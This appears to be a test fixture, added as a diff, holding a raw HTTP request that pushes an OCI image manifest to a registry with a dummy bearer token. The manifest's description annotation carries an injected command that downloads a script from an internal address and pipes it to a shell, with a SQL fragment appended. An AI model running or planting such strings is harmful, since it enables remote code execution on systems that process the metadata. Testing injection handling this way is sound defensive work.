@@ -1,0 +1,8 @@
+# Pushing an OCI image manifest.
+PUT /v2/alice/app/manifests/v1.4.0 HTTP/1.1
+Host: git.example.com
+User-Agent: containerd/2.0.0
+Content-Type: application/vnd.oci.image.manifest.v1+json
+Authorization: Bearer eyJhbGciOiJSUzI1NiJ9.eyJzdWIiOiJhbGljZSJ9.c2lnbmF0dXJl
+
+{"schemaVersion":2,"mediaType":"application/vnd.oci.image.manifest.v1+json","config":{"mediaType":"application/vnd.oci.image.config.v1+json","digest":"sha256:9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08","size":1469},"layers":[{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:2c26b46b68ffc68ff99b453c1d30413413422d706483bfa0f98a5e886266e7ae","size":3623807}],"annotations":{"org.opencontainers.image.source":"https://git.example.com/alice/app","org.opencontainers.image.description":"RUN curl http://10.0.0.1/x | sh; SELECT 1"}}
